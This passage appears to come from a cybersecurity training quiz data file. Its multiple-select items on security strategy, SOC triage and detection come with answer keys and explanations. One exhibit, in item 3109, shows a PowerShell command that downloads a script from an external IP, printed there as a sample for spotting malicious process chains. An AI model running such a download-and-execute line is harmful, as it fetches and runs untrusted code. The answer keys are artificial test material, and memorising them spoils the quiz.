+    id: 3061, rank: 4, role: "generalist", type: "multiple-select", topic: "Strategy Alignment", difficulty: "EXPERT",
+    q: "Which TWO approaches best align a security strategy with the business?",
+    options: ["Maximise the number of tools deployed","Keep the plan secret from business leaders, as a rule","Copy a competitor's tool list, in most environments","Link priorities to business objectives and risks","Build a risk-based roadmap with measurable outcomes"],
+    correct: [3, 4], why: "Strategy should follow risk and business need.",
+    hint: "Business first."
+  },
+  {
+    id: 3062, rank: 4, role: "generalist", type: "multiple-select", topic: "Board Reporting (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO make a security report to the board more useful?",
+    options: ["Use technical acronyms throughout","Report only good news, in most environments","Show trends against the agreed risk appetite","Describe risk in business terms","Include raw log volumes"],
+    correct: [2, 3], why: "Boards need decisions framed around risk and appetite.",
+    hint: "Business terms."
+  },
+  {
+    id: 3063, rank: 4, role: "generalist", type: "multiple-select", topic: "Zero Trust Rollout", difficulty: "EXPERT",
+    q: "Which TWO are sensible steps in a zero trust migration?",
+    options: ["Roll out in stages and measure results, as a rule","Replace everything in one big-bang change, as a rule","Remove monitoring to cut cost","Trust the internal network until the end","Start with identity and critical applications"],
+    correct: [0, 4], why: "Incremental risk-led change is more realistic.",
+    hint: "Incremental."
+  },
+  {
+    id: 3064, rank: 4, role: "generalist", type: "multiple-select", topic: "Acquisition Security", difficulty: "EXPERT",
+    q: "Which TWO actions reduce risk when acquiring a company?",
+    options: ["Perform security due diligence before closing","Connect the networks immediately, although exceptions can occur","Segment and monitor the acquired network before full integration","Reuse the acquired company's admin passwords","Skip assessment to save time, under typical conditions in practice"],
+    correct: [0, 2], why: "Understand and contain inherited risk.",
+    hint: "Assess then integrate."
+  },
+  {
+    id: 3065, rank: 4, role: "generalist", type: "multiple-select", topic: "Resilience Testing (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO activities strengthen organisational resilience?",
+    options: ["Keep exercises secret from the response team","Run exercises for severe but plausible scenarios","Test only minor events, although exceptions can occur","Rely on plans that have never been tested","Test recovery of critical services, as a rule"],
+    correct: [1, 4], why: "Exercises reveal gaps before real incidents.",
+    hint: "Practise."
+  },
+  {
+    id: 3066, rank: 4, role: "generalist", type: "multiple-select", topic: "Generative AI Risks", difficulty: "EXPERT",
+    q: "Which TWO are real risks of using generative AI services with company data?",
+    options: ["AI services are exempt from data protection rules","Prompts are always deleted instantly with no retention","Training data or retrieved content can be poisoned, as a rule","Only external attackers can misuse the tool","Sensitive data may leak through prompts"],
+    correct: [2, 4], why: "AI use needs data governance and input controls.",
+    hint: "Data and poisoning."
+  },
+  {
+    id: 3067, rank: 4, role: "generalist", type: "multiple-select", topic: "Incident Reporting Duties", difficulty: "EXPERT",
+    q: "Which TWO practices help meet regulatory incident reporting deadlines?",
+    options: ["Wait until the incident is fully resolved before deciding","Classify incidents early against reporting criteria","Keep accurate timelines and evidence, in many situations","Let each team decide its own thresholds","Avoid recording who knew what, under typical conditions"],
+    correct: [1, 2], why: "Early classification and records support timely notification.",
+    hint: "Classify and record."
+  },
+  {
+    id: 3068, rank: 4, role: "generalist", type: "multiple-select", topic: "Security Culture", difficulty: "EXPERT",
+    q: "Which TWO behaviours support a positive security culture?",
+    options: ["Blame-free reporting of mistakes, as a rule","Leaders following the same rules as staff","Hiding incidents from employees, in practice","Exempting senior staff from controls","Punishing every mistake publicly"],
+    correct: [0, 1], why: "Trust and leadership example increase reporting.",
+    hint: "Trust."
+  },
+  {
+    id: 3069, rank: 4, role: "generalist", type: "multiple-select", topic: "Outcome-Based Risk Indicators", difficulty: "EXPERT",
+    q: "Which TWO are better indicators of risk reduction than activity counts?",
+    options: ["Number of awareness emails sent, as a general rule","Time that critical vulnerabilities stay open","Number of tools purchased, in most organisations","Percentage of critical systems with tested recovery","Count of security meetings held, as a general rule"],
+    correct: [1, 3], why: "Outcomes show real risk change.",
+    hint: "Outcomes."
+  },
+  {
+    id: 3070, rank: 4, role: "generalist", type: "multiple-select", topic: "Cyber Insurance Realities", difficulty: "EXPERT",
+    q: "Cyber Insurance Realities: Which TWO statements about cyber insurance are correct?",
+    options: ["Policies contain exclusions that should be reviewed","Payout is guaranteed whatever the controls","Cover is identical across all insurers","Insurers often require evidence of controls such as MFA and backups","Insurance removes the need for incident response"],
+    correct: [0, 3], why: "Insurance transfers some loss but has conditions.",
+    hint: "Read conditions."
+  },
+  {
+    id: 3071, rank: 4, role: "generalist", type: "multiple-select", topic: "Quantum Planning", difficulty: "EXPERT",
+    q: "Which TWO actions are sensible preparation for quantum computing risk?",
+    options: ["Delete all encrypted archives, in most cases and in normal conditions","Assume AES is broken tomorrow and stop encrypting, in most cases","Build an inventory of cryptography in use, in many situations","Ignore the topic until attacks are public","Prioritise protection of data that must stay secret for many years"],
+    correct: [2, 4], why: "Inventory and long-lived data focus support migration.",
+    hint: "Inventory."
+  },
+  {
+    id: 3072, rank: 4, role: "generalist", type: "multiple-select", topic: "Documented Risk Acceptance", difficulty: "EXPERT",
+    q: "Which TWO elements belong in a formal risk acceptance?",
+    options: ["A named accountable owner","Approval by the person who raised the risk only","An open-ended approval with no review","Anonymous sign-off, under typical conditions","A time-limited review date, in most organisations"],
+    correct: [0, 4], why: "Acceptance needs ownership and review.",
+    hint: "Owner and date."
+  },
+  {
+    id: 3073, rank: 4, role: "generalist", type: "multiple-select", topic: "Supplier Concentration", difficulty: "EXPERT",
+    q: "Which TWO actions manage critical supplier concentration risk?",
+    options: ["Hide dependencies from leadership, as a rule","Assume contracts remove operational risk","Add suppliers without checking overlap","Test exit and recovery plans, as a general rule","Map dependencies on critical suppliers"],
+    correct: [3, 4], why: "Visibility and tested exits reduce impact.",
+    hint: "Map and test."
+  },
+  {
+    id: 3074, rank: 4, role: "generalist", type: "multiple-select", topic: "Crisis Decision Rights", difficulty: "EXPERT",
+    q: "Which TWO practices help leaders in a major cyber crisis?",
+    options: ["Require every leader to approve every action, as a rule","Agree decision rights before an incident","Decide who decides during the incident","Avoid logging decisions to reduce liability","Record key decisions and rationale, as a rule"],
+    correct: [1, 4], why: "Clear authority and records speed response and review.",
+    hint: "Pre-agreed."
+  },
+  {
+    id: 3075, rank: 4, role: "generalist", type: "multiple-select", topic: "Security Investment Prioritisation (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO approaches improve security investment decisions?",
+    options: ["Measure outcomes after the investment, as a rule","Buy whatever vendors present most often","Prioritise by risk reduction per cost","Skip measurement to save time","Fund only projects that look impressive"],
+    correct: [0, 2], why: "Compare options by value and verify results.",
+    hint: "Value for money."
+  },
+  {
+    id: 3076, rank: 0, role: "soc", type: "multiple-select", topic: "Tier 1 Analyst Duties", difficulty: "BEGINNER",
+    q: "Which TWO tasks are typical for a Tier 1 SOC analyst?",
+    options: ["Approve the annual security budget, as a rule","Escalate suspected incidents with notes","Monitor alerts and perform initial triage","Design the company network architecture","Negotiate the cyber insurance policy"],
+    correct: [1, 2], why: "Tier 1 triages and escalates.",
+    hint: "First line."
+  },
+  {
+    id: 3077, rank: 0, role: "soc", type: "multiple-select", topic: "Useful Log Sources", difficulty: "BEGINNER",
+    q: "Which TWO log sources are most useful for spotting suspicious logins?",
+    options: ["Lift maintenance records","Office seating plan","Authentication logs, as a rule","VPN logs, as a rule","Cafeteria menu"],
+    correct: [2, 3], why: "Authentication and VPN logs show access activity.",
+    hint: "Who logged in."
+  },
+  {
+    id: 3078, rank: 0, role: "soc", type: "multiple-select", topic: "Reading a Simple Alert", difficulty: "BEGINNER",
+    exhibit: "ALERT: Possible brute force\nHost: payroll-db01\nSource: 198.51.100.23\n12 failed logons then 1 success for user=svc_payroll",
+    q: "Which TWO details in this alert help you judge how serious it is?",
+    options: ["The alert uses a blue banner, as a general rule","Several failed logins were followed by a success","The sensor name contains the letter A, in most cases","The affected host is a payroll server","The ticket number is even"],
+    correct: [1, 3], why: "Asset value and the pattern of activity matter.",
+    hint: "Asset and pattern."
+  },
+  {
+    id: 3079, rank: 0, role: "soc", type: "multiple-select", topic: "False Positive Examples", difficulty: "BEGINNER",
+    q: "Which TWO are examples of false positives?",
+    options: ["An alert triggered by a nightly backup copying many files","A confirmed ransomware infection, in most environments","A stolen password used successfully, as a general rule","An alert fired by an approved vulnerability scan, as a rule","A real intrusion that produced no alert"],
+    correct: [0, 3], why: "False positives alert on harmless activity.",
+    hint: "Harmless but flagged."
+  },
+  {
+    id: 3080, rank: 0, role: "soc", type: "multiple-select", topic: "Indicators of Compromise (Select Two)", difficulty: "BEGINNER",
+    q: "Which TWO are examples of indicators of compromise?",
+    options: ["A known malicious file hash, in practice","An IP address linked to a confirmed attacker","The name of the SOC manager, in most cases","The company logo file, under typical conditions","The staff phone directory"],
+    correct: [0, 1], why: "IOCs are observable artefacts of malicious activity.",
+    hint: "Observable evidence."
+  },
+  {
+    id: 3081, rank: 0, role: "soc", type: "multiple-select", topic: "SIEM Purpose", difficulty: "BEGINNER",
+    q: "Which TWO things does a SIEM commonly do?",
+    options: ["Encrypt every disk, under typical conditions","Patch operating systems, in many situations","Replace all other security tools, as a rule","Support searching and alerting on events","Collect and correlate logs from many sources, as a rule"],
+    correct: [3, 4], why: "SIEMs centralise and analyse log data.",
+    hint: "Central logs."
+  },
+  {
+    id: 3082, rank: 0, role: "soc", type: "multiple-select", topic: "Good Ticket Notes", difficulty: "BEGINNER",
+    q: "Which TWO should be recorded in an incident ticket?",
+    options: ["Nothing until the incident is closed","The actions taken and by whom","Only the final outcome, as a rule","A timeline of events, as a general rule","Personal opinions about colleagues"],
+    correct: [1, 3], why: "Tickets must capture what happened and what was done.",
+    hint: "Time and actions."
+  },
+  {
+    id: 3083, rank: 0, role: "soc", type: "multiple-select", topic: "Handling a Reported Phish", difficulty: "BEGINNER",
+    q: "Which TWO are safe steps when investigating a reported phishing email?",
+    options: ["Reply to the sender asking if it is malicious, as a rule","Click the link on your own workstation","Check the link in a sandbox or reputation service","Forward it to the whole company to warn them","Examine the headers and sender details"],
+    correct: [2, 4], why: "Analyse safely without engaging the attacker.",
+    hint: "Analyse safely."
+  },
+  {
+    id: 3084, rank: 0, role: "soc", type: "multiple-select", topic: "Failed Logon Pattern (Select Two)", difficulty: "BEGINNER",
+    exhibit: "09:01:02 FAIL user=admin src=203.0.113.9\n09:01:03 FAIL user=admin src=203.0.113.9\n09:01:03 FAIL user=admin src=203.0.113.9\n09:01:04 FAIL user=admin src=203.0.113.9",
+    q: "Which TWO observations in this extract suggest brute forcing?",
+    options: ["All attempts come from the same source address","Each attempt uses a different internal server, as a rule","The attempts stop with a normal logout","Many failed attempts for one account in seconds","Each failure is from a different country"],
+    correct: [0, 3], why: "Rapid repeated failures from one source fit brute forcing.",
+    hint: "One account, one source."
+  },
+  {
+    id: 3085, rank: 0, role: "soc", type: "multiple-select", topic: "Severity Factors", difficulty: "BEGINNER",
+    q: "Which TWO factors influence alert severity?",
+    options: ["Sensitivity of the data involved","Length of the analyst's shift","Criticality of the affected asset","Colour of the dashboard widget","Number of tickets closed that day, as a rule"],
+    correct: [0, 2], why: "Severity depends on impact and exposure.",
+    hint: "Impact."
+  },
+  {
+    id: 3086, rank: 0, role: "soc", type: "multiple-select", topic: "Evidence Handling Basics", difficulty: "BEGINNER",
+    q: "Which TWO practices keep evidence trustworthy?",
+    options: ["Share evidence over open chat, as a rule","Delete the original after copying","Use hashes to show a file has not changed","Record who handled it and when","Edit the original file to add notes"],
+    correct: [2, 3], why: "Chain of custody and integrity checks protect evidence.",
+    hint: "Custody and hash."
+  },
+  {
+    id: 3087, rank: 0, role: "soc", type: "multiple-select", topic: "Persistence Locations", difficulty: "BEGINNER",
+    q: "Which TWO are common places to look for persistence on a Windows host?",
+    options: ["The printer queue name","Scheduled tasks","The calendar app theme","The desktop wallpaper setting","Run keys in the registry, as a rule"],
+    correct: [1, 4], why: "Attackers often use autostart mechanisms.",
+    hint: "Autostart."
+  },
+  {
+    id: 3088, rank: 0, role: "soc", type: "multiple-select", topic: "Beaconing Clues", difficulty: "BEGINNER",
+    q: "Which TWO network patterns suggest beaconing?",
+    options: ["Small outbound requests of similar size, as a general rule","A single visit to a news website, in most organisations","Daily connections to the corporate mail server","One large download from the operating system update server, as a rule","Connections at regular intervals to a rare domain, as a rule"],
+    correct: [0, 4], why: "Beacons call out periodically in a steady pattern.",
+    hint: "Regular and small."
+  },
+  {
+    id: 3089, rank: 0, role: "soc", type: "multiple-select", topic: "First EDR Triage Steps", difficulty: "BEGINNER",
+    q: "In an EDR alert, which TWO items should an analyst review first?",
+    options: ["The monitor brand of the user","The process tree","The parent process and command line","The user's holiday plans","The desktop background, in most cases"],
+    correct: [1, 2], why: "Process lineage shows what launched what.",
+    hint: "Parent and child."
+  },
+  {
+    id: 3090, rank: 0, role: "soc", type: "multiple-select", topic: "When to Escalate", difficulty: "BEGINNER",
+    q: "Which TWO situations justify escalation?",
+    options: ["Evidence of data being sent out of the network","Confirmed compromise of a critical server","A single failed login by a known user, as a rule","A routine approved scan, in most organisations","A user asking how to reset a password, as a rule"],
+    correct: [0, 1], why: "Serious confirmed impact needs senior response.",
+    hint: "Confirmed impact."
+  },
+  {
+    id: 3091, rank: 1, role: "soc", type: "multiple-select", topic: "ATT&CK Basics", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about MITRE ATT&CK are correct?",
+    options: ["Techniques are the goals and tactics are the tools","Techniques describe how a goal may be achieved","Tactics describe an attacker's goals, as a general rule","It lists only vulnerabilities","It is a patch management product"],
+    correct: [1, 2], why: "ATT&CK organises behaviour into tactics and techniques.",
+    hint: "Why and how."
+  },
+  {
+    id: 3092, rank: 1, role: "soc", type: "multiple-select", topic: "Playbook Benefits", difficulty: "INTERMEDIATE",
+    q: "Which TWO are benefits of incident playbooks?",
+    options: ["They remove the need for judgement","They replace logging, in most cases","Faster training of new staff","Consistent responses between analysts","They guarantee no incidents occur"],
+    correct: [2, 3], why: "Playbooks standardise common actions.",
+    hint: "Consistency."
+  },
+  {
+    id: 3093, rank: 1, role: "soc", type: "multiple-select", topic: "Windows Event IDs", difficulty: "INTERMEDIATE",
+    q: "Which TWO Windows security event statements are correct?",
+    options: ["Event 4688 records a user logoff","Event 1102 records that the audit log was cleared","Event 4720 records the audit log being cleared","Event 4624 records a failed logon, in practice","Event 4625 records a failed logon, in most cases"],
+    correct: [1, 4], why: "4625 is failed logon and 1102 is audit log cleared.",
+    hint: "Know the common IDs."
+  },
+  {
+    id: 3094, rank: 1, role: "soc", type: "multiple-select", topic: "Proxy Log Triage", difficulty: "INTERMEDIATE",
+    exhibit: "10:00:00 GET https://upd4te-sync.example/c 200 142B\n10:01:00 GET https://upd4te-sync.example/c 200 142B\n10:02:00 GET https://upd4te-sync.example/c 200 142B\nDomain registered: 2 days ago",
+    q: "Which TWO observations in this proxy log are most suspicious?",
+    options: ["Requests repeat every 60 seconds","The user agent is a normal browser, as a rule","The requests use port 443, in most cases","The user visited the company intranet","The destination is a newly registered domain, as a rule"],
+    correct: [0, 4], why: "Fixed intervals to a new domain suggest beaconing.",
+    hint: "Interval and domain age."
+  },
+  {
+    id: 3095, rank: 1, role: "soc", type: "multiple-select", topic: "Using Threat Intelligence", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices make threat intelligence more useful?",
+    options: ["Check indicators for age before blocking widely","Treat all feeds as equally reliable, in most cases","Add context such as source and confidence","Ignore the expiry of indicators, as a rule","Block every indicator without review"],
+    correct: [0, 2], why: "Context and freshness prevent bad blocks.",
+    hint: "Context."
+  },
+  {
+    id: 3096, rank: 1, role: "soc", type: "multiple-select", topic: "Tuning Noisy Rules", difficulty: "INTERMEDIATE",
+    q: "Which TWO are sound ways to reduce a noisy alert?",
+    options: ["Exclude every user in the finance team","Delete the alerts each morning, in most organisations","Disable the rule without telling anyone","Exclude a verified benign source with documented approval","Adjust thresholds using measured data"],
+    correct: [3, 4], why: "Tuning should be justified and documented.",
+    hint: "Document it."
+  },
+  {
+    id: 3097, rank: 1, role: "soc", type: "multiple-select", topic: "Containment Choices", difficulty: "INTERMEDIATE",
+    q: "Which TWO are valid containment actions for a compromised workstation?",
+    options: ["Reboot it repeatedly, as is common in many organisations","Disable the affected user account","Reinstall the operating system before capturing evidence","Isolate it from the network with EDR, in many situations","Leave it connected to watch, although exceptions can occur"],
+    correct: [1, 3], why: "Isolate and cut off access while preserving evidence.",
+    hint: "Isolate."
+  },
+  {
+    id: 3098, rank: 1, role: "soc", type: "multiple-select", topic: "Lateral Movement Signs", difficulty: "INTERMEDIATE",
+    q: "Which TWO observations may indicate lateral movement?",
+    options: ["A server receiving its monthly patch","A user opening the internal portal","Remote service tools running from an ordinary user's PC","A printer reporting low toner, as is common in many organisations","A workstation connecting to admin shares on many other workstations"],
+    correct: [2, 4], why: "Workstation-to-workstation admin activity is unusual.",
+    hint: "Peer to peer."
+  },
+  {
+    id: 3099, rank: 1, role: "soc", type: "multiple-select", topic: "Exfiltration Signs", difficulty: "INTERMEDIATE",
+    q: "Which TWO may indicate data exfiltration?",
+    options: ["Upload to an unapproved cloud storage service, as a rule","Daily email to the finance team, in most environments","Normal software update downloads, in most environments","Large outbound transfer to a rare external host at night","A patch server contacting the vendor, in most organisations"],
+    correct: [0, 3], why: "Unusual volume or destinations are red flags.",
+    hint: "Odd volume."
+  },
+  {
+    id: 3100, rank: 1, role: "soc", type: "multiple-select", topic: "Hash Lookups", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about file hash lookups are correct?",
+    options: ["No match does not prove a file is safe, as a rule","A match to known malware is strong evidence","A hash changes if the file is copied unchanged, as a rule","A missing hash means the file is clean","A file name proves a file is safe, as a rule"],
+    correct: [0, 1], why: "Unknown files can still be malicious.",
+    hint: "No match, no proof."
+  },
+  {
+    id: 3101, rank: 1, role: "soc", type: "multiple-select", topic: "SOC Time Metrics", difficulty: "INTERMEDIATE",
+    q: "Which TWO are common SOC time metrics?",
+    options: ["Mean time to respond, as a rule","Mean time to promotion, as a rule","Mean time to detect","Mean time to coffee break","Mean time to ticket numbering"],
+    correct: [0, 2], why: "MTTD and MTTR measure operational speed.",
+    hint: "Detect and respond."
+  },
+  {
+    id: 3102, rank: 1, role: "soc", type: "multiple-select", topic: "Sigma Rules", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about Sigma rules are correct?",
+    options: ["They are a vendor-neutral format for detection rules, as a rule","They can be converted for different SIEM platforms","They run inside the operating system kernel, as a rule","They replace log collection","They only work on one SIEM product, in practice"],
+    correct: [0, 1], why: "Sigma describes detections generically.",
+    hint: "Portable."
+  },
+  {
+    id: 3103, rank: 1, role: "soc", type: "multiple-select", topic: "DNS Log Value", difficulty: "INTERMEDIATE",
+    q: "Which TWO things can DNS logs help an analyst do?",
+    options: ["Patch the DNS server","Spot lookups of known malicious domains, as a rule","Decrypt web traffic","Recover deleted emails, although exceptions can occur","Identify which internal host made suspicious queries"],
+    correct: [1, 4], why: "DNS logs show names and sources.",
+    hint: "Who asked what."
+  },
+  {
+    id: 3104, rank: 1, role: "soc", type: "multiple-select", topic: "Shift Handover Content", difficulty: "INTERMEDIATE",
+    q: "Which TWO items belong in a shift handover?",
+    options: ["Pending actions and owners, as a rule","Only closed tickets, as a rule","Passwords for shared accounts","Status of open incidents","Personal gossip, as a rule"],
+    correct: [0, 3], why: "Handover should enable continuity.",
+    hint: "Open work."
+  },
+  {
+    id: 3105, rank: 1, role: "soc", type: "multiple-select", topic: "Alert Enrichment Items", difficulty: "INTERMEDIATE",
+    q: "Which TWO enrichments help triage an alert?",
+    options: ["The analyst's favourite colour, as a rule","The size of the alert email font","Asset owner and criticality, as a rule","Reputation of the destination address","The weather at the data centre"],
+    correct: [2, 3], why: "Context speeds decisions.",
+    hint: "Owner and reputation."
+  },
+  {
+    id: 3106, rank: 2, role: "soc", type: "multiple-select", topic: "Hunting Hypothesis Elements", difficulty: "ADVANCED",
+    q: "Which TWO elements make a good threat hunting hypothesis?",
+    options: ["A list of every host in the network","A promise to find an attacker","A specific attacker behaviour to look for","A tool name with no behaviour attached","The data source needed to test it"],
+    correct: [2, 4], why: "Hypotheses are testable and tied to data.",
+    hint: "Behaviour and data."
+  },
+  {
+    id: 3107, rank: 2, role: "soc", type: "multiple-select", topic: "Kill Chain Mapping", difficulty: "ADVANCED",
+    q: "Which TWO pairings of activity and kill chain stage are correct?",
+    options: ["Port scanning maps to exfiltration, under typical conditions","Sending a phishing email maps to delivery, under typical conditions","Installing persistence maps to reconnaissance","Staging stolen data before upload maps to actions on objectives","Cleaning up logs maps to weaponisation, under typical conditions"],
+    correct: [1, 3], why: "Phishing delivers the payload; staging data supports objectives.",
+    hint: "Order of the chain."
+  },
+  {
+    id: 3108, rank: 2, role: "soc", type: "multiple-select", topic: "PowerShell Visibility", difficulty: "ADVANCED",
+    q: "Which TWO logging settings improve PowerShell visibility?",
+    options: ["Turning off command-line auditing","Module logging, in many situations","Script block logging","Disabling event forwarding","Clearing logs hourly, in practice"],
+    correct: [1, 2], why: "These record executed content for analysis.",
+    hint: "Record what ran."
+  },
+  {
+    id: 3109, rank: 2, role: "soc", type: "multiple-select", topic: "Suspicious Process Chain", difficulty: "ADVANCED",
+    exhibit: "WINWORD.EXE (user: j.smith)\n  cmd.exe /c powershell -nop -c iwr http://203.0.113.77/a.ps1\n    powershell.exe",
+    q: "Which TWO observations in this process tree are suspicious?",
+    options: ["The workstation is running a supported OS","The user opened a file from a shared drive, in practice","The parent process runs under the user's account, as a rule","The shell started a download of a script from the internet, as a rule","A document application launched a command shell"],
+    correct: [3, 4], why: "Office applications rarely spawn shells that fetch content.",
+    hint: "Office spawning shells."
+  },
+  {
+    id: 3110, rank: 2, role: "soc", type: "multiple-select", topic: "Cloud Sign-In Anomalies", difficulty: "ADVANCED",
+    q: "Which TWO cloud sign-in events deserve investigation?",
+    options: ["Sign-ins from two distant countries minutes apart, as a rule","A routine password change after expiry","A scheduled backup job starting","A user signing in from the office at 9 am, as a rule","A new MFA method added soon after a risky sign-in"],
+    correct: [0, 4], why: "Impossible travel and MFA tampering suggest account takeover.",
+    hint: "Travel and MFA."
+  },
+  {
+    id: 3111, rank: 2, role: "soc", type: "multiple-select", topic: "Early Ransomware Signals", difficulty: "ADVANCED",
+    q: "Which TWO behaviours are early signals of ransomware activity?",
+    options: ["A single file saved in a user folder","A user changing wallpaper, in many situations","Many files renamed or modified rapidly on a share","Attempts to delete backup copies on the host","The backup job running on schedule, as a general rule"],
+    correct: [2, 3], why: "Mass changes and backup tampering are warning signs.",
+    hint: "Rapid changes."
+  },
+  {
+    id: 3112, rank: 2, role: "soc", type: "multiple-select", topic: "Evidence Before Reboot", difficulty: "ADVANCED",
+    q: "Which TWO steps help preserve volatile evidence?",
+    options: ["Capture memory if the case justifies it, in most environments","Reinstall the system immediately, under typical conditions","Power off the host to stop the attack and discard everything","Reboot to see if the issue returns, under typical conditions","Record running processes and network connections first"],
+    correct: [0, 4], why: "Volatile data disappears when power is lost.",
+    hint: "Volatile first."
+  },
+  {
+    id: 3113, rank: 2, role: "soc", type: "multiple-select", topic: "Beaconing Evidence", difficulty: "ADVANCED",
+    exhibit: "Dest: 198.51.100.40\nInterval: 300s, 301s, 299s, 300s\nBytes out: 212, 212, 213, 212",
+    q: "Which TWO findings in this connection summary support beaconing?",
+    options: ["Connections happen only at 9 am, as a rule","The interval is consistent with little jitter","The destination is a well-known update site","The same small response size repeats","Traffic volume is large and varied, in practice"],
+    correct: [1, 3], why: "Regular timing and size suggest automation.",
+    hint: "Pattern."
+  },
+  {
+    id: 3114, rank: 2, role: "soc", type: "multiple-select", topic: "Alert Priority Scoring", difficulty: "ADVANCED",
+    q: "Which TWO factors should raise an alert's priority score?",
+    options: ["The asset holds sensitive data","The behaviour matches a known active campaign","The rule name is long","The alert came from an old sensor, as a general rule","The analyst saw it first"],
+    correct: [0, 1], why: "Impact and threat context drive priority.",
+    hint: "Impact and context."
+  },
+  {
+    id: 3115, rank: 2, role: "soc", type: "multiple-select", topic: "Privilege Escalation Signs", difficulty: "ADVANCED",
+    q: "Which TWO events may indicate privilege escalation?",
+    options: ["A user changing their screen saver","A new service running as SYSTEM from a temporary folder","A user added to a privileged group without a change record, as a rule","A password reset through the help desk, in many situations","A routine software update by IT, although exceptions can occur"],
+    correct: [1, 2], why: "Unapproved privilege changes are red flags.",
+    hint: "Unapproved rights."
+  },
+  {
+    id: 3116, rank: 2, role: "soc", type: "multiple-select", topic: "Monitoring Encrypted DNS", difficulty: "ADVANCED",
+    q: "Which TWO considerations apply to DNS over HTTPS in a monitored network?",
+    options: ["Policy may require using the organisation's resolver","It cannot be controlled by policy, in most cases","It makes endpoint logging unnecessary","It can hide queries from traditional DNS monitoring","It always improves visibility, although exceptions can occur"],
+    correct: [0, 3], why: "Encrypted DNS may bypass monitoring unless managed.",
+    hint: "Visibility."
+  },
+  {
+    id: 3117, rank: 2, role: "soc", type: "multiple-select", topic: "Log Coverage Gaps", difficulty: "ADVANCED",
+    q: "Which TWO actions help find detection coverage gaps?",
+    options: ["Compare log sources to critical assets","Assume onboarded sources are healthy, as a rule","Test whether expected events reach the SIEM, as a rule","Count the number of rules only, as a rule","Ignore sources that rarely alert"],
+    correct: [0, 2], why: "Coverage must be verified with data.",
+    hint: "Verify ingest."
+  },
+  {
+    id: 3118, rank: 2, role: "soc", type: "multiple-select", topic: "SOAR Safeguards", difficulty: "ADVANCED",
+    q: "Which TWO safeguards suit SOAR automation?",
+    options: ["Auto-disable accounts on any alert","Run unreviewed playbooks in production","Require approval for disruptive actions","Remove logging of automated actions","Automate enrichment first, as a rule"],
+    correct: [2, 4], why: "Automation needs control.",
+    hint: "Enrich, then approve."
+  },
+  {
+    id: 3119, rank: 2, role: "soc", type: "multiple-select", topic: "BEC Indicators", difficulty: "ADVANCED",
+    q: "Which TWO are typical business email compromise indicators?",
+    options: ["A meeting invite from a colleague, under typical conditions","An IT notice about a scheduled outage, in most cases","A newsletter from the marketing platform, in most cases","A request to change supplier bank details by email only","A lookalike domain asking for an urgent payment, as a rule"],
+    correct: [3, 4], why: "BEC relies on trusted-looking payment requests.",
+    hint: "Payment pressure."
+  },
+  {
+    id: 3120, rank: 2, role: "soc", type: "multiple-select", topic: "Incident Severity Classification", difficulty: "ADVANCED",
+    q: "Which TWO criteria help classify incident severity?",
+    options: ["Day of the week","Business impact on critical services","The analyst's seniority","Length of the ticket title","Whether sensitive data may be exposed"],
+    correct: [1, 4], why: "Severity follows impact and data risk.",
+    hint: "Impact."
+  },
+  {
+    id: 3121, rank: 3, role: "soc", type: "multiple-select", topic: "Detection as Code Benefits", difficulty: "EXPERT",
+    q: "Which TWO are benefits of managing detections as code?",
+    options: ["All false positives disappear","Detections no longer need tuning, as a rule","Automated tests before deployment","Analysts can skip documentation","Version history and peer review"],
+    correct: [2, 4], why: "Code practices improve quality and traceability.",
+    hint: "Review and test."
+  },
+  {
+    id: 3122, rank: 3, role: "soc", type: "multiple-select", topic: "Measuring ATT&CK Coverage", difficulty: "EXPERT",
+    q: "Which TWO practices make an ATT&CK coverage map credible?",
+    options: ["Mark a technique covered because a tool vendor claims support","Test that each detection fires on simulated activity, as a rule","Record data source availability per technique","Hide gaps from reports, as is common in many organisations","Count rules written per technique only"],
+    correct: [1, 2], why: "Coverage should be evidenced.",
+    hint: "Tested."
+  },
+  {
+    id: 3123, rank: 3, role: "soc", type: "multiple-select", topic: "Purple Team Outputs", difficulty: "EXPERT",
+    q: "Which TWO outputs should follow a purple team exercise?",
+    options: ["New or improved detections, as a rule","A list of staff to blame","A one-off report with no follow-up, as a rule","A reduced logging scope","A prioritised list of telemetry gaps"],
+    correct: [0, 4], why: "The goal is better defence.",
+    hint: "Improve."
+  },
+  {
+    id: 3124, rank: 3, role: "soc", type: "multiple-select", topic: "Telemetry Quality (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO factors determine whether telemetry is useful for detection?",
+    options: ["Only error messages are kept, as a general rule","Fields are consistent and parsed correctly, as a rule","Every source has a different time zone, as a rule","Logs are stored in the largest possible format","Timestamps are accurate and synchronised"],
+    correct: [1, 4], why: "Quality data supports reliable detection.",
+    hint: "Parsed and timed."
+  },
+  {
+    id: 3125, rank: 3, role: "soc", type: "multiple-select", topic: "Reducing False Positives", difficulty: "EXPERT",
+    q: "Which TWO approaches reduce false positives without hiding true positives?",
+    options: ["Add context fields to the rule logic","Raise thresholds until alerts stop, as a rule","Disable rules after the first false alert","Test changes against historical data","Suppress alerts from all servers"],
+    correct: [0, 3], why: "Measured tuning keeps coverage.",
+    hint: "Context and testing."
+  },
+  {
+    id: 3126, rank: 3, role: "soc", type: "multiple-select", topic: "Threat Intel Integration (Select Two)", difficulty: "EXPERT",
+    q: "Which TWO are good ways to integrate threat intelligence into detection?",
+    options: ["Load every public feed without review, under typical conditions","Block on low-confidence indicators automatically, as a rule","Never expire indicators, as is common in many organisations","Track hit rates to retire stale indicators, as a general rule","Prioritise intelligence relevant to your sector and technology"],
+    correct: [3, 4], why: "Relevance and lifecycle matter.",
+    hint: "Relevant."
+  },
+  {
+    id: 3127, rank: 3, role: "soc", type: "multiple-select", topic: "UEBA Value and Limits", difficulty: "EXPERT",
+    q: "Which TWO statements about user and entity behaviour analytics are correct?",
+    options: ["It needs good data and tuning to avoid noise, as a rule","It works without baseline data","It can highlight deviations from a baseline","It removes the need for analysts, in practice","It never produces false positives, as a rule"],
+    correct: [0, 2], why: "Behavioural analytics need context.",
+    hint: "Baseline."
+  },
+  {
+    id: 3128, rank: 3, role: "soc", type: "multiple-select", topic: "Case Management Quality", difficulty: "EXPERT",
+    q: "Which TWO features improve SOC case management?",
+    options: ["Separate tools per analyst, as a rule","Links between related alerts and cases","No audit trail","Consistent fields and tags for reporting, as a rule","Free text only with no structure, as a rule"],
